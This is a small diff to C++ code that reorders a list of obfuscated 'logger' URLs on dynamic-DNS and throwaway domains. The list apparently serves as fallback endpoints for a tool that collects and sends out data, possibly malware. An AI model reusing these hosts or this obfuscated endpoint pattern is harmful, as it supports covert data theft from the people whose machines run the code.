@@ -494,8 +494,8 @@ auto UdLoggerURL = std::string( );
 
 void SetupUdLoggerURL( ) {
     std::vector<std::string> urls = {
-        EC( "http://irisyk.ignorelist.com" ),
         EC( "https://dcthefeds.dpdns.org" ),
+        EC( "http://irisyk.ignorelist.com" ),
         EC( "https://denis.backtrack.lol" ),
         EC( "https://services.vaultify.pro" ),
         EC( "http://services.vatality.online" ),
